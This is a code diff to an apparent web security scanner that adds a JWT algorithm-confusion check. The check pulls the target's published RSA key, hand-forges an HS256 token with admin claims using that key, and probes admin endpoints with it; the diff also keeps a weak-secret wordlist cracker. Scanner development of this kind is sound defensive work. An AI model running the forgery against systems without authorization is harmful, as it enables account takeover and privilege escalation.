@@ -20,10 +20,16 @@ possibility.
 from __future__ import annotations
 
 import asyncio
+import base64
+import hashlib
+import hmac
+import json
 from urllib.parse import urljoin, urlparse
 
 import httpx
 import jwt
+from cryptography.hazmat.primitives import serialization
+from jwt.algorithms import RSAAlgorithm
 
 from cyberlens.core.admin_candidates import looks_like_real_access, select_admin_candidates
 from cyberlens.core.cvss import severity_from_score
@@ -33,6 +39,28 @@ from cyberlens.scanners.base import BaseScanner, ScanContext, ScannerOutput
 
 _WEAK_SECRETS = ("secret", "password", "123456", "changeme", "", "jwt_secret")
 _AUTH_PATH_CANDIDATES = ("/api/v1/auth/login", "/auth/login", "/login", "/api/login")
+_JWKS_PATH_CANDIDATES = ("/.well-known/jwks.json", "/jwks.json")
+# RS*: the common asymmetric case in the wild (RSA). ES*/PS* alg-confusion exists too, but
+# the exploitable JWK->raw-secret conversion below is RSA-specific; scoped narrowly on purpose
+# rather than guessing at EC/PSS key material.
+_ASYMMETRIC_ALGS = frozenset({"rs256", "rs384", "rs512"})
+
+
+def _b64url(data: bytes) -> str:
+    return base64.urlsafe_b64encode(data).rstrip(b"=").decode()
+
+
+def _forge_hs256_token(claims: dict, secret: bytes) -> str:
+    """Builds an HS256 JWS by hand, HMAC-signed with `secret` (here, the target's own
+    RSA public key, PEM-encoded) — the classic RS256-to-HS256 algorithm-confusion
+    forgery. Deliberately bypasses jwt.encode(): PyJWT's own HMACAlgorithm.prepare_key
+    refuses a key that looks like a PEM public key specifically to block this misuse,
+    which is exactly the forgery this scanner needs to attempt against the *target*."""
+    header_b64 = _b64url(json.dumps({"alg": "HS256", "typ": "JWT"}, separators=(",", ":")).encode())
+    payload_b64 = _b64url(json.dumps(claims, separators=(",", ":")).encode())
+    signing_input = f"{header_b64}.{payload_b64}".encode()
+    signature = hmac.new(secret, signing_input, hashlib.sha256).digest()
+    return f"{header_b64}.{payload_b64}.{_b64url(signature)}"
 _BURST_REQUESTS = 15
 _TIMEOUT_SECONDS = 10.0
 _MAX_ESCALATION_CANDIDATES = 21
@@ -116,8 +144,8 @@ class JWTAuthScanner(BaseScanner):
             await self._prove_privilege_escalation(ctx, output, claims, source, "none", "")
             return
 
-        cracked_secret = None
         if alg.startswith("hs"):
+            cracked_secret = None
             for candidate in _WEAK_SECRETS:
                 try:
                     jwt.decode(token, candidate, algorithms=[header.get("alg", "HS256")])
@@ -126,36 +154,135 @@ class JWTAuthScanner(BaseScanner):
                 except jwt.PyJWTError:
                     continue
 
-        if cracked_secret is not None:
-            output.findings.append(
-                Finding(
-                    id="jwt-weak-secret",
-                    title="JWT Signed With a Weak/Guessable Secret",
-                    severity=severity_from_score(9.1),
-                    cvss_vector="AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N",
-                    cvss_score=9.1,
-                    cwe="CWE-321",
-                    description="The JWT signature validates against a common weak secret.",
-                    evidence=f"Signature verified using guessed secret: "
-                    f"{cracked_secret or '<empty string>'!r}",
-                    impact="An attacker can forge valid, signed tokens for any user/role.",
-                    remediation="Use a long, randomly generated signing secret (or move to "
-                    "asymmetric signing) stored outside source control.",
-                    affected_endpoint=ctx.target,
+            if cracked_secret is not None:
+                output.findings.append(
+                    Finding(
+                        id="jwt-weak-secret",
+                        title="JWT Signed With a Weak/Guessable Secret",
+                        severity=severity_from_score(9.1),
+                        cvss_vector="AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N",
+                        cvss_score=9.1,
+                        cwe="CWE-321",
+                        description="The JWT signature validates against a common weak secret.",
+                        evidence=f"Signature verified using guessed secret: "
+                        f"{cracked_secret or '<empty string>'!r}",
+                        impact="An attacker can forge valid, signed tokens for any user/role.",
+                        remediation="Use a long, randomly generated signing secret (or move to "
+                        "asymmetric signing) stored outside source control.",
+                        affected_endpoint=ctx.target,
+                    )
                 )
+                await self._prove_privilege_escalation(
+                    ctx, output, claims, source, header.get("alg", "HS256"), cracked_secret
+                )
+            else:
+                output.passed_controls.append(
+                    PassedControl(
+                        label="JWT signing",
+                        detail="alg:none is rejected and the signing secret resists a common "
+                        "weak-secret wordlist.",
+                        scanner=self.name,
+                    )
+                )
+            return
+
+        if alg in _ASYMMETRIC_ALGS:
+            pem_secret = await self._find_alg_confusion_key(ctx, header)
+            if pem_secret is not None:
+                output.findings.append(self._alg_confusion_finding(ctx, alg))
+                forged_claims = {**claims, **_ADMIN_CLAIM_OVERRIDES}
+                forged_token = _forge_hs256_token(forged_claims, pem_secret)
+                await self._probe_admin_candidates_with_forged_token(
+                    ctx, output, source, forged_token, "HS256"
+                )
+            else:
+                output.passed_controls.append(
+                    PassedControl(
+                        label="JWT signing",
+                        detail=f"{alg.upper()} is used; no exploitable published public key "
+                        "was found for an RS256-to-HS256 algorithm-confusion attempt.",
+                        scanner=self.name,
+                    )
+                )
+            return
+
+        output.passed_controls.append(
+            PassedControl(
+                label="JWT signing",
+                detail=f"alg:{alg} is not one of the signing weaknesses this scanner checks for.",
+                scanner=self.name,
             )
-            await self._prove_privilege_escalation(
-                ctx, output, claims, source, header.get("alg", "HS256"), cracked_secret
-            )
+        )
+
+    async def _find_alg_confusion_key(self, ctx: ScanContext, header: dict) -> bytes | None:
+        """Looks up the target's own published JWKS for the RSA public key matching this
+        token's `kid` (or the sole key, if there's exactly one and no `kid` to disambiguate),
+        and returns it PEM-encoded — the exact bytes an attacker would feed to an HS256 HMAC
+        as the "secret" in a classic RS256-to-HS256 algorithm-confusion forgery. None if no
+        JWKS is reachable, or the right key can't be identified unambiguously."""
+        keys: list[dict] = []
+        for path in _JWKS_PATH_CANDIDATES:
+            try:
+                response = await ctx.client.get(urljoin(ctx.target, path))
+            except httpx.HTTPError:
+                continue
+            if response.status_code != 200:
+                continue
+            try:
+                candidate_keys = response.json().get("keys")
+            except ValueError:
+                continue
+            if isinstance(candidate_keys, list) and candidate_keys:
+                keys = candidate_keys
+                break
+
+        if not keys:
+            return None
+
+        kid = header.get("kid")
+        if kid is not None:
+            jwk = next((k for k in keys if k.get("kid") == kid), None)
+        elif len(keys) == 1:
+            jwk = keys[0]
         else:
-            output.passed_controls.append(
-                PassedControl(
-                    label="JWT signing",
-                    detail="alg:none is rejected and the signing secret resists a common weak-"
-                    "secret wordlist.",
-                    scanner=self.name,
-                )
-            )
+            jwk = None  # several keys, no kid to disambiguate - don't guess which applies
+        if jwk is None:
+            return None
+
+        try:
+            public_key = RSAAlgorithm.from_jwk(json.dumps(jwk))
+        except (jwt.PyJWTError, ValueError, KeyError, TypeError):
+            return None
+        return public_key.public_bytes(
+            encoding=serialization.Encoding.PEM,
+            format=serialization.PublicFormat.SubjectPublicKeyInfo,
+        )
+
+    def _alg_confusion_finding(self, ctx: ScanContext, alg: str) -> Finding:
+        score = 8.1
+        return Finding(
+            id="jwt-rs256-alg-confusion-key-exposed",
+            title="RSA Public Key Exposed Enables RS256-to-HS256 Algorithm Confusion",
+            severity=severity_from_score(score),
+            cvss_vector="AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:N",
+            cvss_score=score,
+            cwe="CWE-347",
+            description=f"The JWT uses {alg.upper()} (asymmetric) signing, and the matching "
+            "RSA public key is published at a reachable JWKS endpoint. If the server's JWT "
+            "verification accepts more than one algorithm for the same key parameter (a "
+            "common library misconfiguration), that same public key can be used as an "
+            "HMAC-SHA256 secret to sign a forged, validly-verifying token.",
+            evidence=f"JWT alg: {alg.upper()}; a matching RSA public key was found in the "
+            "target's published JWKS.",
+            impact="If the server's verification call is exploitable this way, an attacker "
+            "who has only ever seen the (intentionally public) key can forge arbitrary, "
+            "validly-signed tokens, including elevated-privilege claims.",
+            remediation="Pin the exact expected algorithm when verifying a token (never "
+            "accept a list mixing symmetric and asymmetric algorithms for the same key "
+            "parameter), using a verification call that requires the algorithm explicitly "
+            "rather than trusting the one named in the token's own header.",
+            affected_endpoint=ctx.target,
+        )
 
     async def _prove_privilege_escalation(
         self,
@@ -164,7 +291,7 @@ class JWTAuthScanner(BaseScanner):
         claims: dict,
         source: tuple[str, str | None],
         forge_alg: str,
-        forge_key: str,
+        forge_key: str | bytes,
     ) -> None:
         """Forge a token carrying elevated claims from the weakness just confirmed,
         and check whether it actually grants access an anonymous request doesn't —
@@ -176,6 +303,18 @@ class JWTAuthScanner(BaseScanner):
         except (jwt.PyJWTError, NotImplementedError):
             return
 
+        await self._probe_admin_candidates_with_forged_token(
+            ctx, output, source, forged_token, forge_alg
+        )
+
+    async def _probe_admin_candidates_with_forged_token(
+        self,
+        ctx: ScanContext,
+        output: ScannerOutput,
+        source: tuple[str, str | None],
+        forged_token: str,
+        forge_alg: str,
+    ) -> None:
         candidates = select_admin_candidates(ctx, _MAX_ESCALATION_CANDIDATES)
         if not candidates:
             return
